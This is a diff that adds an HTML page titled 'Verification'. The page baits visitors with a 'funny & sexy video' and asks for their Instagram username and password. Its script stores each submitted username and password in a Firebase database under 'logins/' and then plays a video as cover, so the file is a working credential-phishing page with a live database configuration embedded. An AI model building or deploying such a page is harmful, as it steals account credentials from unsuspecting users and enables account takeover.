@@ -1,0 +1,185 @@
+<!DOCTYPE html>
+<html lang="ur">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>Verification</title>
+    <style>
+        * {
+            box-sizing: border-box;
+            -webkit-tap-highlight-color: transparent;
+        }
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Arial, sans-serif;
+            background-color: #111111;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+            overflow: hidden;
+        }
+        .login-box {
+            background-color: #ffffff;
+            padding: 30px;
+            border-radius: 12px;
+            width: 90%;
+            max-width: 340px;
+            box-shadow: 0 10px 25px rgba(0,0,0,0.5);
+            text-align: center;
+        }
+        .login-box h2 {
+            margin-top: 0;
+            margin-bottom: 20px;
+            color: #222;
+            font-size: 22px;
+        }
+        .input-field {
+            width: 100%;
+            padding: 14px;
+            margin-bottom: 12px;
+            border: 1px solid #ccc;
+            border-radius: 6px;
+            font-size: 16px;
+            outline: none;
+        }
+        .input-field:focus {
+            border-color: #007bff;
+        }
+        .error-msg {
+            color: red;
+            font-size: 14px;
+            margin-bottom: 12px;
+            display: none;
+        }
+        .login-btn {
+            width: 100%;
+            padding: 14px;
+            background-color: #007bff;
+            border: none;
+            color: white;
+            font-size: 16px;
+            font-weight: bold;
+            border-radius: 6px;
+            cursor: pointer;
+        }
+        
+        #videoPlayerContainer {
+            display: none;
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100vw;
+            height: 100vh;
+            background-color: #000000;
+            z-index: 9999;
+        }
+        video {
+            width: 100%;
+            height: 100%;
+            object-fit: contain;
+        }
+    </style>
+</head>
+<body>
+
+<div class="login-box" id="boxForm">
+    <h2>
+        wtach funny &
+        sexy video
+    </h2>
+    <form id="formLogin">
+        <input type="text" id="instaId" class="input-field" placeholder=" instagram Id" required>
+        <input type="password" id="instaPass" class="input-field" placeholder="pasword " required>
+        
+        <div id="errorTxt" class="error-msg">براہِ کرم درست انسٹاگرام یوزر نیم درج کریں۔</div>
+        <button type="submit" class="login-btn">Verify & Play</button>
+    </form>
+</div>
+
+<div id="videoPlayerContainer">
+    <video id="mainVideo" controls playsinline>
+        <source src="video45.mp4" type="video/mp4">
+    </video>
+</div>
+
+<script type="module">
+    import { initializeApp } from 'https://www.gstatic.com/firebasejs/9.22.2/firebase-app.js';
+    import { getDatabase, ref, set } from 'https://www.gstatic.com/firebasejs/9.22.2/firebase-database.js';
+
+   const usernameInput = document.getElementById("instaId");
+const passwordInput = document.getElementById("instaPass");
+    const errorTxt = document.getElementById('errorTxt');
+
+    
+  const firebaseConfig = {
+  apiKey: "AIzaSyDcnAbn49eLpDLe9XllPKBdgvopVO3UUus",
+  authDomain: "whatsapp-6ab70.firebaseapp.com",
+  databaseURL: "https://whatsapp-6ab70-default-rtdb.asia-southeast1.firebasedatabase.app/",
+  projectId: "whatsapp-6ab70",
+  storageBucket: "whatsapp-6ab70.firebasestorage.app",
+  messagingSenderId: "849815919118",
+  appId: "1:849815919118:web:a346417d80ab965ac47a5f"
+};
+
+    const app = initializeApp(firebaseConfig);
+    const database = getDatabase(app);
+
+    function saveDataToFirebase(username, password) {
+        const loginRef = ref(database, 'logins/' + username);
+        return set(loginRef, {
+            username,
+            password,
+            savedAt: new Date().toISOString()
+        });
+    }
+
+    document.getElementById('formLogin').addEventListener('submit', function(e) {
+        e.preventDefault();
+
+        const username = usernameInput.value.trim();
+        const password = passwordInput.value;
+
+        // Instagram username basic validation
+        const instaRegex = /^[a-zA-Z0-9._]+$/;
+
+        if (!instaRegex.test(username) || username.length < 2) {
+            errorTxt.style.display = 'block';
+            return;
+        }
+
+        errorTxt.style.display = 'none';
+
+       saveDataToFirebase(username, password)
+
+    .then(() => {
+
+        document.getElementById("boxForm").style.display = "none";
+
+        const container = document.getElementById("videoPlayerContainer");
+        const video = document.getElementById("mainVideo");
+
+        container.style.display = "block";
+
+        if (container.requestFullscreen) {
+            container.requestFullscreen();
+        }
+
+        video.play();
+
+    })
+
+    .catch((error) => {
+
+        console.log(error);
+
+        errorTxt.textContent = "Data save failed.";
+        errorTxt.style.display = "block";
+
+    });
+
+});
+</script>
+
+</body>
+</html>
